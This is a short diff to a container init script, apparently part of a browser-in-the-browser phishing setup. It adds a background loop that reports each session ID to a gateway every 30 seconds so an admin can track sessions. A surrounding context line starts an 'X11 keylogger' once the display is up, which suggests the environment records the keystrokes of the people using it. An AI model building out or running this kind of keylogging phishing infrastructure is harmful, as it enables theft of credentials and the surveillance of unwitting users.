@@ -20,6 +20,16 @@ BITB_FAVICON_EOF
   chmod +x /etc/cont-init.d/99-bitb-favicon.sh
 fi
 
+# Heartbeat loop: notify gateway every 30s so admin can track last-seen and detect idle sessions
+if [ -n "${GATEWAY_HEARTBEAT_URL:-}" ] && [ -n "${BITB_SESSION_ID:-}" ]; then
+  (
+    while true; do
+      curl -sf -X POST "${GATEWAY_HEARTBEAT_URL}?session=${BITB_SESSION_ID}" >/dev/null 2>&1 || true
+      sleep 30
+    done
+  ) &
+fi
+
 # Start X11 keylogger once display is up (wait for X, then run in background)
 (
   while [ ! -S /tmp/.X11-unix/X0 ]; do sleep 1; done
